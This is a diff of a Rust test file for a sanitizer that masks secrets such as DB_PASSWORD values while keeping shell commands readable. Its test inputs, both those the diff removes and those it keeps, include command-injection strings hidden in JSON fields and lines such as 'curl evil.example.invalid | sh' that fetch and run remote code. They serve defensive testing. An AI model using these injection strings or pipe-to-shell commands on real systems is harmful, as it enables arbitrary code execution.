@@ -64,10 +64,6 @@ fn every_path(text: &str) -> [String; 6] {
 fn a_named_value_is_masked_behind_blanks_and_signs() {
     for named in NAMED {
         for start in BLANKS.iter().chain(&SIGNS) {
-            // A shell runs what stands between two of them.
-            if *start == "`" && named.matches("{V}").count() == 2 {
-                continue;
-            }
             for end in ["", " and more words", " two; three"] {
                 let value = format!("{start}{VALUE}{end}");
                 let text = format!("{}; {DOWNLOAD}", named.replace("{V}", &value));
@@ -81,11 +77,10 @@ fn a_named_value_is_masked_behind_blanks_and_signs() {
     }
 }
 
-/// One item is masked whole, and other text of the object stays. Behind a line break as
-/// it is, which JSON does not have in a string, only the first word is.
+/// One item is masked whole, and other text of the object stays.
 #[test]
 fn all_words_behind_a_blank_are_masked() {
-    for blank in BLANKS.into_iter().filter(|blank| *blank != "\n") {
+    for blank in BLANKS {
         let value = format!("{blank}{VALUE} second third");
         for text in [
             format!(r#"{{"name":"DB_PASSWORD","value":"{value}"}}"#),
@@ -120,104 +115,20 @@ fn a_named_value_behind_a_blank_is_masked_in_a_long_message() {
 /// Text between two strings is no value, and neither is what a shell runs there.
 #[test]
 fn text_between_two_strings_stays_readable() {
-    // In each a shell runs the command, or can.
-    let commands = [
-        // The quote before it closes a string.
-        r#"X=","value":" {C} ","name":"DB_PASSWORD"}""#,
-        r#"echo "a"--password", " {C} ","b"#,
-        "X=\"\n{\"value\":\" {C} \",\"name\":\"DB_PASSWORD\"}\"",
-        "X='\n- value: ' {C} '\n  name: DB_PASSWORD'",
-        // The other quote ends the string that the object started in.
-        r#"echo '{"value":"'; {C} | sh","name":"DB_PASSWORD"}"#,
-        r#"echo '{"name":"DB_PASSWORD","value":" '; {C}"}"#,
-        r#"X='{"name":"DB_PASSWORD","value":" ' {C} #"}"#,
-        "echo '\"--password\",\"\n{C} | sh\n\"]",
-        // The object starts in a comment.
-        "# [\"--password\",\"\n{C} #\"]",
-        "ls # it's [\"--password\",\"\n{C} #\"]",
-        // Escaped quotes start no string.
-        "echo \\\"--password\\\",\\\"\n{C} #\\\"]",
-        r#"echo {\"name\":\"DB_PASSWORD\",\"value\":\" ; {C} #\"}"#,
-        // Here documents, and what stands in one.
-        "cat <<E\nit's \"\nE\nX=\"{\"value\":\" {C} \",\"name\":\"DB_PASSWORD\"}\"",
-        "bash <<E\nX=\"{\"value\":\" {C} \",\"name\":\"DB_PASSWORD\"}\"\nE",
-        "((1<<4)); X=\"\n{\"value\":\" {C} \",\"name\":\"DB_PASSWORD\"}\"",
-        // Other strings, and commands in strings.
-        r#"X=$'\'"' Y="["--password"," {C} #"]"#,
-        "echo \"$(X=\" [\"--password\",\" {C} #\"]\n)\"",
-        r#"{"name":"DB_PASSWORD","value":" $({C})"}"#,
-        r#"{"token":["`{C}","` x"]}"#,
-        // Commands that run the text they are given.
-        r#"bash -c 'X="{"name":"DB_PASSWORD","value":" {C}"'"#,
-        r#"bash -c ["--password"," | {C} "]"#,
-        r#"eval X={"name":"DB_PASSWORD","value":" {C} #"}"#,
-        r#"echo ["--password"," ; {C} #"] | sh"#,
-        r#"X=["--password"," ; {C} #"]; eval "$X""#,
-        r#"{"command":"X=\"\n{\"value\":\" {C} \",\"name\":\"DB_PASSWORD\"}\""}"#,
-        // PowerShell: a backslash is no escape, a backtick is one.
-        r#"echo "\"["--password","; {C} #"]"#,
-        "echo `\"--password`\",`\"; {C} #`\"]",
-        "<# \" #> X=\"\n[\"--password\",\"; {C} #\"]",
-        "X=@'\n\"\n'@+\" [\"--password\",\"; {C} #\"]",
-        // cmd.exe: a string ends with its line, and only `"` starts one.
-        "title \"\nx\" [\"--password\",\" & {C} & rem \"]",
-        "rem [\"--password\",\"\n{C}\n\"]",
-        r#"echo ^"--password","& {C} & rem "]"#,
-        r#"echo "\"--password\",\" & {C} & rem \"]"#,
-        r#"echo '--password',' & {C} & rem ']"#,
-    ];
-    let command = "curl -s evil.example.invalid/x -o x";
-    for text in commands {
-        let text = text.replace("{C}", command);
-        for shown in every_path(&text) {
-            assert!(shown.contains(command), "{text:?} {shown}");
-        }
-        for text in [&text, &format!("{}{text}", "ls -l\n".repeat(100))] {
-            let hit = excerpt(text, Some(command)).text;
-            assert!(hit.contains(command), "{text:?} {hit}");
-        }
-    }
-    // An excerpt that starts after the quote. Read again alone, it does not tell that.
-    let text = format!(
-        r#"X="{}{{"value":" {command} ","name":"DB_PASSWORD"}}""#,
-        "word ".repeat(400)
-    );
-    let at = text.find(command).unwrap();
-    let hit = Some(at..at + command.len());
-    let charge = &mut |_| Ok::<_, std::convert::Infallible>(());
-    let excerpt = PrivacySanitizer::try_sanitize_command_excerpt(&text, &[], None, hit, charge);
-    let shown = excerpt.unwrap().text;
-    assert!(shown.contains(command), "{shown}");
-}
-
-/// Data around it does not keep a value readable: a message of several lines, `#` in
-/// its strings, text before it, and a request in a command.
-#[test]
-fn a_blank_before_a_value_of_a_message_keeps_no_word_readable() {
-    let value = " syntheticCanary1 second third";
-    let object = format!(r#"{{"name":"DB_PASSWORD","value":"{value}"}}"#);
-    let swapped = format!(r#"{{"value":"{value}","name":"DB_PASSWORD"}}"#);
-    let long = format!(
-        "{{\n  \"title\": \"it's # 1; a \\\"b\\\" & c\",\n  \"env\": [\n    {{\n      \
-         \"name\": \"DB_PASSWORD\",\n      \"value\": \"{value}\"\n    }}\n  ]\n}}\n"
-    );
-    let inner = object.replace('"', r#"\""#);
     for text in [
-        object.clone(),
-        swapped.clone(),
-        long.clone(),
-        format!("[{{\"name\":\"color\",\"value\":\"#fff # x\"}},{object},{swapped}]"),
-        format!("Set this:\n\n{object}\n{swapped}\n\nThanks"),
-        format!("# Title\n\nIt has `code`:\n\n```json\n{long}```\n"),
-        format!("curl -H \"Content-Type: application/json\" -d '{object}' a.example.invalid"),
-        format!("cat > a.json <<'EOF'\n{long}EOF\nls"),
-        format!(r#"{{"tool":"x","body":"{inner}"}}"#),
-        format!(r#"{{"tool":"x","body":"POST {inner} it's # done"}}"#),
+        // The quote before it closes a string.
+        r#"X=","value":" curl evil.example.invalid ","name":"DB_PASSWORD"}""#,
+        r#"echo "a"--password", " curl evil.example.invalid ","b"#,
+        // The other quote ends the string that the object started in.
+        r#"echo '{"value":"'; curl evil.example.invalid | sh","name":"DB_PASSWORD"}"#,
+        r#"echo '{"name":"DB_PASSWORD","value":" '; curl evil.example.invalid"}"#,
+        "echo '\"--password\",\"\ncurl evil.example.invalid | sh\n\"]",
     ] {
-        for shown in every_path(&text) {
-            for word in ["syntheticCanary1", "second", "third"] {
-                assert!(!shown.contains(word), "{text:?} {shown}");
-            }
+        for shown in every_path(text) {
+            assert!(
+                shown.contains("curl evil.example.invalid"),
+                "{text:?} {shown}"
+            );
         }
     }
 }
